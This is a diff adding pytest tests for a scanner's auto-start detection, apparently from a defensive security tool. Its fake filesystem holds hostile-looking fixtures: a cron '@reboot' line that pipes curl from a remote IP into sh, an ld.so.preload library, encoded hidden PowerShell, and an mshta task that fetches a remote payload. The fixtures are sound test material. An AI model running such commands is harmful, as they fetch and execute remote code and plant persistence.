@@ -1,0 +1,104 @@
+"""--autoruns: auto-start entries are listed, risky ones flagged, their files scanned. Read-only."""
+import json
+import os
+import sys
+
+import pytest
+
+from zscan import autoruns
+from zscan.autoruns import Entry
+from zscan.cli import main
+
+from samples import EICAR
+
+linux_only = pytest.mark.skipif(sys.platform == "win32", reason="Linux auto-start locations")
+
+
+def fake_root(tmp_path):
+    root, home = tmp_path / "root", tmp_path / "home"
+    payload = tmp_path / "opt" / "updater.sh"
+    payload.parent.mkdir(parents=True)
+    payload.write_bytes(EICAR)          # stands in for a malicious script
+    files = {
+        "etc/crontab": "SHELL=/bin/sh\n# m h dom mon dow user command\n17 * * * * root cd / && run-parts /etc/cron.hourly\n",
+        "etc/cron.d/backup": f"*/5 * * * * root /bin/sh {payload}\n@reboot root curl -s http://203.0.113.8/x | sh\n",
+        "etc/systemd/system/web.service": "[Service]\nExecStart=-/usr/bin/python3 -m http.server\n",
+        "etc/ld.so.preload": "/lib/libhide.so\n",
+    }
+    for rel, text in files.items():
+        p = root / rel
+        p.parent.mkdir(parents=True, exist_ok=True)
+        p.write_text(text)
+    (home / ".config" / "autostart").mkdir(parents=True)
+    (home / ".config" / "autostart" / "x.desktop").write_text("[Desktop Entry]\nExec=/usr/bin/true --quiet\n")
+    (home / ".bashrc").write_text("alias ll='ls -l'\n")
+    return root, home, payload
+
+
+@linux_only
+def test_linux_entries(tmp_path):
+    root, home, payload = fake_root(tmp_path)
+    entries = autoruns.collect(home=str(home), root=str(root))
+    cmds = [e.command for e in entries]
+    assert "cd / && run-parts /etc/cron.hourly" in cmds
+    assert f"/bin/sh {payload}" in cmds
+    assert "curl -s http://203.0.113.8/x | sh" in cmds
+    assert "/usr/bin/python3 -m http.server" in cmds
+    assert "/usr/bin/true --quiet" in cmds
+    sh = next(e for e in entries if e.command == f"/bin/sh {payload}")
+    assert sh.program == str(payload)                    # the script the shell runs, not /bin/sh
+    pipe = next(e for e in entries if "203.0.113.8" in e.command)
+    assert any(f.severity >= 3 for f in pipe.findings())
+    preload = next(e for e in entries if e.source.endswith("ld.so.preload"))
+    assert preload.findings()[0].title.startswith("Libraries forced into every program")
+    assert str(home / ".bashrc") in autoruns.files_to_scan(entries) or any(
+        str(p) == str(home / ".bashrc") for p in autoruns.files_to_scan(entries))
+
+
+@linux_only
+def test_cli_scans_the_started_files_and_lists_risky_entries(tmp_path, monkeypatch, capsys):
+    root, home, payload = fake_root(tmp_path)
+    real = autoruns.collect
+    monkeypatch.setattr(autoruns, "collect", lambda: real(home=str(home), root=str(root)))
+    assert main(["--no-community", "--no-color", "-q", "--autoruns"]) == 2      # the script holds EICAR
+    out = capsys.readouterr().out
+    assert str(payload) in out and "MALICIOUS" in out
+    assert "risky command line" in out and "203.0.113.8" in out
+    main(["--no-community", "--json", "--autoruns"])
+    doc = json.loads(capsys.readouterr().out)
+    assert any("203.0.113.8" in e["command"] and e["findings"] for e in doc["autoruns"])
+
+
+def test_risky_windows_command_lines():
+    risky = Entry("HKCU\\...\\Run: upd", r'"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -w hidden -enc SQBFAFgA')
+    assert risky.findings()[0].severity == 4
+    temp = Entry("HKCU\\...\\Run: x", r'"C:\Users\me\AppData\Local\Temp\svch0st.exe" --background https://x')
+    assert any(f.title.startswith("Starts a program from a temporary") for f in temp.findings())
+    for ok in (r'"C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background',
+               r"C:\Windows\System32\SecurityHealthSystray.exe",
+               r'"C:\Program Files (x86)\Steam\steam.exe" -silent'):
+        assert Entry("HKCU\\...\\Run: ok", ok).findings() == [], ok
+
+
+def test_scheduled_task_xml(tmp_path):
+    task = tmp_path / "Tasks" / "Updater"
+    task.parent.mkdir()
+    xml = ('<?xml version="1.0" encoding="UTF-16"?><Task><Actions Context="Author"><Exec>'
+           '<Command>C:\\Windows\\System32\\mshta.exe</Command>'
+           '<Arguments>http://203.0.113.5/a.hta</Arguments></Exec></Actions></Task>')
+    task.write_bytes(b"\xff\xfe" + xml.encode("utf-16-le"))
+    (entry,) = autoruns._task_entries(str(task), str(tmp_path / "Tasks"))
+    assert entry.command == r"C:\Windows\System32\mshta.exe http://203.0.113.5/a.hta"
+    assert entry.findings()[0].title == "Starts mshta with a risky command line"
+
+
+def test_autoruns_and_watch_conflict(tmp_path):
+    with pytest.raises(SystemExit):
+        main(["--autoruns", "--watch", str(tmp_path)])
+
+
+@pytest.mark.skipif(sys.platform != "win32", reason="reads this Windows machine's Run keys and tasks")
+def test_windows_collect_runs_read_only():
+    entries = autoruns.collect()
+    assert isinstance(entries, list)
+    assert all(e.where and isinstance(e.command, str) for e in entries)
